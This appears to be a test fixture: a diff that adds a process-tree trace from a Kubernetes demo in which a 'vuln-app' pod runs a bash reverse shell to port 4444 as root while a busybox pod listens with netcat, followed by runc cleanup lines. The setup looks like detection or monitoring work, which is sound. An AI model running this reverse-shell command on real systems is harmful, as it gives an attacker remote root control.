@@ -1,0 +1,15 @@
+- /bin/bash  (uid=0)  [ns=demo pod=vuln-app-6b9f568b7-nxwn7 image=docker.io/library/vuln-app:0.1]
+    - /usr/bin/timeout "5 bash -c "bash -i >& /dev/tcp/10.244.1.14/4444 0>&1""  (uid=0)  [ns=demo pod=vuln-app-6b9f568b7-nxwn7 image=docker.io/library/vuln-app:0.1]
+        - /usr/bin/bash "-c "bash -i >& /dev/tcp/10.244.1.14/4444 0>&1""  (uid=0)  [ns=demo pod=vuln-app-6b9f568b7-nxwn7 image=docker.io/library/vuln-app:0.1]
+            - /usr/bin/bash "-c "bash -i >& /dev/tcp/10.244.1.14/4444 0>&1""  (uid=0)  [ns=demo pod=vuln-app-6b9f568b7-nxwn7 image=docker.io/library/vuln-app:0.1]
+            - /usr/bin/bash "-i"  (uid=0)  [ns=demo pod=vuln-app-6b9f568b7-nxwn7 image=docker.io/library/vuln-app:0.1]
+
+- /usr/local/bin/containerd-shim-runc-v2 "-namespace k8s.io -id 535b029a45268a18efad5ea355ef4f110d2a1990b8a57df90db8cda066316435 -address /run/containerd/containerd.sock"  (uid=0)
+    - /bin/nc "-l -p 4444"  (uid=0)  [ns=demo pod=listener image=docker.io/library/busybox:latest]
+    - /usr/local/sbin/runc "--root /run/containerd/runc/k8s.io --log /run/containerd/io.containerd.runtime.v2.task/k8s.io/3b6248e75dead4458d7d87e94a5de6983d056d5ed2c6f416b17f00a1e6dc4bcb/log.json --log-format json --systemd-cgroup kill --all 3b6248e75dead4458d7d87e94a5de6983d056d5ed2c6f416b17f00a1e6dc4bcb 9"  (uid=0)
+    - /usr/local/sbin/runc "--root /run/containerd/runc/k8s.io --log /run/containerd/io.containerd.runtime.v2.task/k8s.io/3b6248e75dead4458d7d87e94a5de6983d056d5ed2c6f416b17f00a1e6dc4bcb/log.json --log-format json --systemd-cgroup delete 3b6248e75dead4458d7d87e94a5de6983d056d5ed2c6f416b17f00a1e6dc4bcb"  (uid=0)
+    - /usr/local/sbin/runc "--root /run/containerd/runc/k8s.io --log /run/containerd/io.containerd.runtime.v2.task/k8s.io/535b029a45268a18efad5ea355ef4f110d2a1990b8a57df90db8cda066316435/log.json --log-format json --systemd-cgroup kill 535b029a45268a18efad5ea355ef4f110d2a1990b8a57df90db8cda066316435 9"  (uid=0)
+        - /usr/local/sbin/runc "--root /run/containerd/runc/k8s.io --log /run/containerd/io.containerd.runtime.v2.task/k8s.io/535b029a45268a18efad5ea355ef4f110d2a1990b8a57df90db8cda066316435/log.json --log-format json --systemd-cgroup kill 535b029a45268a18efad5ea355ef4f110d2a1990b8a57df90db8cda066316435 9"  (uid=0)
+    - /usr/local/sbin/runc "--root /run/containerd/runc/k8s.io --log /run/containerd/io.containerd.runtime.v2.task/k8s.io/535b029a45268a18efad5ea355ef4f110d2a1990b8a57df90db8cda066316435/log.json --log-format json --systemd-cgroup kill --all 535b029a45268a18efad5ea355ef4f110d2a1990b8a57df90db8cda066316435 9"  (uid=0)
+    - /usr/local/sbin/runc "--root /run/containerd/runc/k8s.io --log /run/containerd/io.containerd.runtime.v2.task/k8s.io/535b029a45268a18efad5ea355ef4f110d2a1990b8a57df90db8cda066316435/log.json --log-format json --systemd-cgroup delete 535b029a45268a18efad5ea355ef4f110d2a1990b8a57df90db8cda066316435"  (uid=0)
+
